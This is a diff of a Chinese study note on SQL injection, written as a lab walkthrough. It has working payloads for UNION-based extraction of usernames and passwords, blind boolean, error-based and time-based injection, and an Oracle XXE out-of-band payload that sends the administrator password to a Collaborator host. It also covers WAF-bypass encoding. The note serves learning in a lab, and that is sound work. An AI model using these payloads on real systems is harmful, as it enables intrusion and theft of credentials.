@@ -3,7 +3,6 @@ title: SQLi
 date: 2026-12-16
 ---
 
-
 # SQL 注入（SQLi）
 
 ## 原理
@@ -36,7 +35,7 @@ https://insecure-website.com/products?category=Gifts'--
 SELECT * FROM products WHERE category = 'Gifts'--' AND released = 1
 ```
 
-`--` 是 SQL 中的注释。这意味着查询的其余部分被解读为一条评论，实际上将其移除。在此示例中，这意味着查询不再包含 `AND released = 1`。因此，所有产品都会被展示，包括尚未发布的产品。
+`--` 是 SQL 中的注释。这意味着查询的其余部分被解读为一条注释，实际上将其移除。在此示例中，这意味着查询不再包含 `AND released = 1`。因此，所有产品都会被展示，包括尚未发布的产品。
 
 ### 例 1：WHERE 子句中存在的 SQL 注入漏洞，允许检索隐藏数据
 
@@ -74,98 +73,148 @@ SELECT * FROM products
 
 即查询这个表中的所有内容。
 
-![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_16_1.png)
+![2026_12_16_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_16_1.png)
 
 ### 例 2：允许绕过登录的 SQL 注入漏洞
 
 该题与上一题的逻辑一样，没有过滤，直接拼接语句，查询语句相似，所以输入账号然后闭合再用注释将密码的部分注释掉，这样就可以达到免密登录的效果。
 
-![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_16_2.png)
-
+![2026_12_16_2.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_16_2.png)
 
 ## SQL 注入 UNION 攻击（联合注入）
-如果确认了存在sqli，那么可以使用该关键字从数据库中的其他表检索数据UNION。这通常被称为 SQL 注入 UNION 攻击。
-该关键字允许您执行一个或多个额外查询，并将结果附加到原始查询中。例如：UNIONSELECT
+
+如果确认了存在sqli，那么可以使用 `UNION` 关键字从数据库中的其他表检索数据。这通常被称为 SQL 注入 UNION 攻击。
+
+该关键字允许您执行一个或多个额外查询，并将结果附加到原始查询中。例如 `UNION SELECT`：
+
 ```sql
 SELECT a, b FROM table1 UNION SELECT c, d FROM table2
 ```
+
 此 SQL 查询返回一个包含table1两个列的单一结果集，包含来自 a和b 的列值，以及table2中的c列和d列 。
+
 要让UNION查询正常工作，必须满足两个关键要求：
+
 - 各个查询必须返回相同数量的列。
 - 每个列中的数据类型必须在各个查询之间兼容。
+
 ### 确定所需列数
+
 在执行UNION 联合注入时，有两种有效的方法可以确定原始查询返回了多少列。
-一种方法是注入一系ORDER BY列子句，并递增指定的列索引直到出现错误。例如WHERE，如果注入点是原始查询子句内的引号字符串，您需要提交：
+
+一种方法是注入一系列 `ORDER BY` 列子句，并递增指定的列索引直到出现错误。例如，如果注入点是原始查询 WHERE 子句内的引号字符串，您需要提交：
+
 ```sql
 ' ORDER BY 1--
 ' ORDER BY 2--
 ' ORDER BY 3--
 etc.
 ```
-这一系列有效载荷修改了原始查询，使结果按结果集中的不同列排序。子句中的列可以通过其索引指定，因此无需知道任何列的名称。当指定的列索引超过结果集中的实际列数时，数据库会返回错误，例如：ORDER BY
+
+这一系列有效载荷修改了原始查询，使结果按结果集中的不同列排序。子句中的列可以通过其索引指定，因此无需知道任何列的名称。当指定的列索引超过结果集中的实际列数时，数据库会返回错误，例如：
+
 ```
 The ORDER BY position number 3 is out of range of the number of items in the select list.
 ```
-第二种方法涉及提交一系列有效载荷，UNION SELECT指定不同数量的空值：
+
+第二种方法涉及提交一系列有效载荷，`UNION SELECT` 指定不同数量的空值：
+
 ```sql
 ' UNION SELECT NULL--
 ' UNION SELECT NULL,NULL--
 ' UNION SELECT NULL,NULL,NULL--
 etc.
 ```
+
 如果空值的数量与列数不匹配，数据库会返回错误，例如：
+
 ```
 All queries combined using a UNION, INTERSECT or EXCEPT operator must have an equal number of expressions in their target lists.
 ```
+
 ### 例题1：SQL 注入 UNION 攻击，确定查询返回的列数
+
 这题只是让我找出这个表有多少列，所以用order by 和union select NULL可以测出来
-![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_19_1.png)
-![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_19_2.png)
+
+![2026_12_19_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_19_1.png)
+
+![2026_12_19_2.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_19_2.png)
+
 ## 数据库专用语法
-在 Oracle（甲骨文） 上，每次SELECT查询都必须使用FROM该关键字并指定一个有效的表。Oracle 上有一个名为dual的内置表，可以用于这个目的。所以在 Oracle 上注入的查询需要看起来像：
+
+在 Oracle（甲骨文）上，每次 `SELECT` 查询都必须使用 `FROM` 关键字并指定一个有效的表。Oracle 上有一个名为 `dual` 的内置表，可以用于这个目的。所以在 Oracle 上注入的查询需要看起来像：
+
 ```sql
 ' UNION SELECT NULL FROM DUAL--
 ```
-所描述的有效载荷使用双破折号注释序列，在注入点之后对原始查询的剩余部分进行注释。在 MySQL 中，双破折号序列后必须跟一个空格。或者，也可以使用哈希字符来标识评论。--#
+
+所描述的有效载荷使用双破折号注释序列，在注入点之后对原始查询的剩余部分进行注释。在 MySQL 中，双破折号序列后必须跟一个空格。或者，也可以使用哈希字符 `#` 来标识注释。
+
 有关数据库特定语法的更多细节，请参见 SQL 注入速查表（文章结尾）。
+
 ## 查找具有实用数据类型的列
+
 SQL 注入 UNION 攻击使您能够从注入查询中获取结果。你想要检索的有趣数据通常是字符串形式。这意味着您需要在原始查询结果中找到一个或多个列，其数据类型为字符串数据或与字符串数据兼容。
-确定所需列数后，您可以探测每个列，测试其是否能保存字符串数据。您可以提交一系列负载，这些负载依次为每一列输入字符串值。例如UNION SELECT，如果查询返回四列，您需要提交：
+
+确定所需列数后，您可以探测每个列，测试其是否能保存字符串数据。您可以提交一系列负载，这些负载依次为每一列输入字符串值。例如，如果查询返回四列，您需要提交：
+
 ```sql
 ' UNION SELECT 'a',NULL,NULL,NULL--
 ' UNION SELECT NULL,'a',NULL,NULL--
 ' UNION SELECT NULL,NULL,'a',NULL--
 ' UNION SELECT NULL,NULL,NULL,'a'--
 ```
+
 如果列数据类型与字符串数据不兼容，注入的查询将导致数据库错误，例如：
+
 ```
 Conversion failed when converting the varchar value 'a' to data type int.
 ```
+
 如果没有发生错误，且应用程序响应包含包括注入字符串值在内的额外内容，那么相关列适合用于检索字符串数据。
+
 ### 例题2：SQL 注入 UNION 攻击，查找包含文本的列
-该题目让我们用指定的文本测试出回显位，该指定文本叫pxu8VQ。所以用该方法一个个试就可以了' UNION SELECT 'a',NULL,NULL,NULL--
-![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_19_3.png)
-## 使用UNION联合注入获取有数据库中的数据
+
+该题目让我们用指定的文本测试出回显位，该指定文本叫pxu8VQ。所以用该方法一个个试就可以了 `' UNION SELECT 'a',NULL,NULL,NULL--`
+
+![2026_12_19_3.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_19_3.png)
+
+## 使用 UNION 联合注入获取数据库中的数据
+
 当你确定了原始查询返回的列数，并找到哪些列可以回显数据时，你就可以检索到数据库的数据了。
+
 假设：
+
 - 原始查询返回两列，这两个列都可以存储字符串数据。
 - 注入点是子句内引号的WHERE字符串。
 - 数据库包含一个名为users的表，列为username和password
+
 在此示例中，可以通过提交输入来检索users表的内容：
+
 ```sql
 ' UNION SELECT username, password FROM users--
 ```
+
 为了执行此攻击，你需要知道users有一个名为username和password的两列的表被调用。没有这些信息，你只能猜测这些表和列的名称。所有现代数据库都提供了检查数据库结构并确定其包含哪些表和列的方法。
+
 ### 例题3：SQL 注入 UNION 攻击，从其他表检索数据
-该题目让我们获取administrator这个账号的密码，且给我提供了列名，表名，所以我们就不用去查找了。直接查找当前表的两个列的数据即可，'union+select+username,password+from+users+--+
-![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_19_4.png)
+
+该题目让我们获取administrator这个账号的密码，且给我提供了列名，表名，所以我们就不用去查找了。直接查找当前表的两个列的数据即可，`'union+select+username,password+from+users+--+`
+
+![2026_12_19_4.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_19_4.png)
+
 ## 在单一列中检索多个值
+
 在某些情况下，前一个示例中的查询可能只返回单一列。
+
 可以通过将多个值串接在一起，在该单一列中同时检索多个值。你可以包含分隔符，以便区分合并后的值。例如，在 Oracle 上，你可以提交以下输入：
+
 ```sql
 ' UNION SELECT username || '~' || password FROM users--
 ```
+
 查询结果包含所有用户名和密码，例如：
+
 ```
 ...
 administrator~s3cure
@@ -173,15 +222,24 @@ wiener~peter
 carlos~montoya
 ...
 ```
+
 ### 例题4：SQL 注入 UNION 攻击，在单一列中检索多个值
-这题让我们在一个查询中查到两个列的值，用这个方法' UNION SELECT username || '~' || password FROM users--
-![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_19_5.png)
+
+这题让我们在一个查询中查到两个列的值，用这个方法 `' UNION SELECT username || '~' || password FROM users--`
+
+![2026_12_19_5.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_19_5.png)
+
 ## 在 SQL 注入攻击中检查数据库
+
 要利用 SQL 注入漏洞，通常需要查找有关数据库的信息。这包括：
+
 - 数据库软件的类型和版本。
 - 数据库中包含的表和列。
+
 ### 查询数据库类型和版本
+
 你可以通过注入特定提供者的查询来确定数据库类型和版本，看看其中一个是否有效
+
 以下是一些用于确定某些流行数据库类型数据库版本的查询：
 
 | 数据库类型 | 查询 |
@@ -190,23 +248,32 @@ carlos~montoya
 | Oracle | `SELECT * FROM v$version` |
 | PostgreSQL | `SELECT version()` |
 
-例如UNION，你可以使用以下输入的攻击：
+例如，你可以使用以下输入进行攻击：
+
 ```sql
 ' UNION SELECT @@version--
 ```
+
 这可能会返回以下输出。在这种情况下，您可以确认数据库为 Microsoft SQL Server，并查看所使用的版本：
+
 ```
 Microsoft SQL Server 2016 (SP2) (KB4052908) - 13.0.5026.0 (X64)
 Mar 18 2018 09:11:49
 Copyright (c) Microsoft Corporation
 Standard Edition (64-bit) on Windows Server 2016 Standard 10.0 <X64> (Build 14393: ) (Hypervisor)
 ```
+
 ### 例题5：SQL 注入攻击，在 Oracle 上查询数据库类型和版本
-该题让我们查找该数据库的版本，我们使用v$version来查找，但我们得先确认有多少列，用该方法'+UNION+SELECT+'abc','def'+FROM+dual-- 然后用'+UNION+SELECT+BANNER,+NULL+FROM+v$version--即可显示数据库版本
-![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_19_6.png)
+
+该题让我们查找该数据库的版本，我们使用v$version来查找，但我们得先确认有多少列，用该方法 `'+UNION+SELECT+'abc','def'+FROM+dual--` 然后用 `'+UNION+SELECT+BANNER,+NULL+FROM+v$version--` 即可显示数据库版本
+
+![2026_12_19_6.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_19_6.png)
+
 ### 例题6：SQL 注入攻击，在 MySQL 和 Microsoft 上查询数据库类型和版本
-原理和例题5差不多，但用'union+select+NULL,NULL+--+测出多少列，再用'union+select+@@version,version()+--+显示版本
-![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_19_7.png)
+
+原理和例题5差不多，但用 `'union+select+NULL,NULL+--+` 测出多少列，再用 `'union+select+@@version,version()+--+` 显示版本
+
+![2026_12_19_7.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_19_7.png)
 
 ## 列出数据库内容
 
@@ -256,7 +323,7 @@ MyDatabase     dbo           Users       Password     varchar
 
 经过测试发现有两个列，两个列都是回显位，然后 `version()` 输出版本，所以后端的数据库类型是 PostgreSQL。
 
-![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_20_1.png)
+![2026_12_20_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_20_1.png)
 
 然后就查有哪些表：
 
@@ -266,7 +333,7 @@ MyDatabase     dbo           Users       Password     varchar
 
 但发现输出了很多表，经过观察除了 `pg_*`、`information_schema` 自身这些系统表或视图外，只剩一个表 `users_fxetmc`。所以这个就是我们要查的表。
 
-![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_20_2.png)
+![2026_12_20_2.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_20_2.png)
 
 找到目标的表后就要查找表中有哪些列，用：
 
@@ -276,7 +343,7 @@ MyDatabase     dbo           Users       Password     varchar
 
 发现有三个列。
 
-![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_20_3.png)
+![2026_12_20_3.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_20_3.png)
 
 观察这三个列发现其中 `username_brxrtk` 和 `password_fkrbge` 是我们需要的，所以现在直接查这两个列中的内容，用：
 
@@ -286,7 +353,7 @@ MyDatabase     dbo           Users       Password     varchar
 
 然后就获得目标的账号和密码了。
 
-![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_20_4.png)
+![2026_12_20_4.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_20_4.png)
 
 ### 列出 Oracle 数据库的内容
 
@@ -316,7 +383,7 @@ SELECT * FROM all_tab_columns WHERE table_name = 'USERS'
 
 查回显位和有多少个列。
 
-![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_20_5.png)
+![2026_12_20_5.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_20_5.png)
 
 经过测试：
 
@@ -330,7 +397,7 @@ SELECT * FROM all_tab_columns WHERE table_name = 'USERS'
 'union+select+table_name,null+from+all_tables+--+
 ```
 
-![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_20_6.png)
+![2026_12_20_6.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_20_6.png)
 
 发现给了很多表，根据上一题的经验，猜测这里还是有很多内置表，所以过滤掉没有 user 的，发现 `USERS_ZXFXNI` 是我们的目标表，所以直接查这个表有哪些列，用：
 
@@ -338,12 +405,11 @@ SELECT * FROM all_tab_columns WHERE table_name = 'USERS'
 'union+select+column_name,null+from+all_tab_columns+where+table_name+=+'USERS_ZXFXNI'+--+
 ```
 
-![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_20_7.png)
+![2026_12_20_7.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_20_7.png)
 
 查到列后，查 `USERNAME_GDQQKV` 列和 `PASSWORD_DWAKZA` 列中的内容，获得 administrator 的账户和密码。
 
-![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_20_8.png)
-
+![2026_12_20_8.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_20_8.png)
 
 ## 什么是盲 SQL 注入？
 
@@ -375,7 +441,9 @@ SELECT TrackingId FROM TrackedUsers WHERE TrackingId = 'u5YD3PapBcR4lN3e7Tj4'
 ```
 
 这些值中的第一个值会导致查询返回结果，因为注入的条件为真。因此 `AND '1'='1`，会显示“欢迎回来”消息。
+
 第二个值会导致查询不返回任何结果，因为注入的条件为假。“欢迎回来”的信息并不是显示。
+
 这使我们能够确定任何单一注入条件的答案，并逐块提取数据。
 
 例如，假设有一个名为 Users 的表，列为 Username 和 Password，以及一个名为 Administrator 的用户。您可以通过发送一系列输入，逐个字符测试密码来确定该用户的密码。
@@ -440,12 +508,11 @@ AND (SELECT 'a' FROM users WHERE username='administrator' AND LENGTH(password)>1
 
 获取密码，这边用 bp 的爆破去获取密码，懒得写脚本。
 
-![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_21_1.png)
+![2026_12_21_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_21_1.png)
 
-![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_21_2.png)
+![2026_12_21_2.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_21_2.png)
 
 然后按照顺序拼出密码就好了。
-
 
 ## SQL 注入盲注笔记
 
@@ -483,7 +550,7 @@ AND (SELECT 'a' FROM users WHERE username='administrator' AND LENGTH(password)>1
 '||(select case when length(password)=20 then to_char(1/0) else '' end from users where username='administrator')||'
 ```
 
-![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_22_1.png)
+![2026_12_22_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_22_1.png)
 
 然后稍微变形一下，查找密码的第一个字符是什么：
 
@@ -491,15 +558,13 @@ AND (SELECT 'a' FROM users WHERE username='administrator' AND LENGTH(password)>1
 '||(select case when substr(password,1,1)='a' then to_char(1/0) else '' end from users where username='administrator')||'
 ```
 
-![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_22_2.png)
+![2026_12_22_2.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_22_2.png)
 
 然后进一步爆破：
 
-![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_22_3.png)
+![2026_12_22_3.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_22_3.png)
 
 然后把结果按照顺序拼起来，就获得密码了。
-
----
 
 ## 报错注入
 
@@ -535,13 +600,11 @@ ERROR: invalid input syntax for type integer: "Example data"
 
 那么用 `' and 1=cast((select username from users limit 1) as int) --` 可以查出第一个用户名（用 `limit 1` 是因为无法同时显示所有内容；去掉 cookie 值是因为长度超出上限了）。
 
-![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_22_4.png)
+![2026_12_22_4.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_22_4.png)
 
 把 username 换成 password，就获得 Administrator 用户的密码了。
 
-![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_22_5.png)
-
----
+![2026_12_22_5.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_22_5.png)
 
 ## 时间盲注
 
@@ -572,19 +635,15 @@ ERROR: invalid input syntax for type integer: "Example data"
 
 然后用 `' %3Bselect case when (1=1) then pg_sleep(3) else pg_sleep(0) end --` 找到查询 payload 的雏形（`%3B` 是 `;`，这里用了 SQL 的堆叠注入）。
 
-![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_22_6.png)
+![2026_12_22_6.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_22_6.png)
 
 然后用 `'%3Bselect case when(username='administrator' AND LENGTH(password)>19) then pg_sleep(3) else pg_sleep(0) end from users --` 测试出密码的长度。
 
 最后用 `'%3Bselect case when(username='administrator' AND substr(password,1,1)='a') then pg_sleep(3) else pg_sleep(0) end from users --` 跑脚本，最后做出来。
 
-![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_22_7.png)
+![2026_12_22_7.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_22_7.png)
 
 然后进一步爆破，然后将密码拼起来就好。
-
-
-
----
 
 ## 利用带外（OAST）技术进行盲 SQL 注入
 
@@ -618,7 +677,7 @@ ERROR: invalid input syntax for type integer: "Example data"
 '+union+select+extractvalue(xmltype('<%3fxml+version%3d"1.0"+encoding%3d"UTF-8"%3f><!DOCTYPE+root+[+<!ENTITY+%25+remote+SYSTEM+"http%3a//BURP-COLLABORATOR-SUBDOMAIN/">+%25remote%3b]>'),'/l')+FROM+dual--
 ```
 
-![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_22_8.png)
+![2026_12_22_8.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_22_8.png)
 
 这个 payload 利用了 XXE（外部实体注入），然后解析了这个 url，所以 Burp Collaborator 能收到 DNS 查询。但好像因为我用的是校园网，可能有神秘力量，导致我没收到任何的结果。
 
@@ -646,12 +705,11 @@ S3cure.cwcsgt05ikji0n1f2qlzn5118sek29.burpcollaborator.net
 '+UNION+SELECT+EXTRACTVALUE(xmltype('<%3fxml+version%3d"1.0"+encoding%3d"UTF-8"%3f><!DOCTYPE+root+[+<!ENTITY+%25+remote+SYSTEM+"http%3a//'||(SELECT+password+FROM+users+WHERE+username%3d'administrator')||'.BURP-COLLABORATOR-SUBDOMAIN/">+%25remote%3b]>'),'/l')+FROM+dual--
 ```
 
-![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_22_9.png)
+![2026_12_22_9.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_22_9.png)
 
 在 Burp Collaborator 面板中获得密码：
 
-![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_22_x.png)
-
+![2026_12_22_x.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_22_x.png)
 
 ## 二阶 SQL 注入（二次注入）
 
@@ -710,10 +768,8 @@ SELECT * FROM information_schema.tables
 
 用bp的 Hackvertor 插件
 
-```sql
+```text
 <@hex_entities>1 UNION SELECT username || '~' || password FROM users -- </@hex_entities>
 ```
-![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_23_1.png)
 
-
-
+![2026_12_23_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_23_1.png)
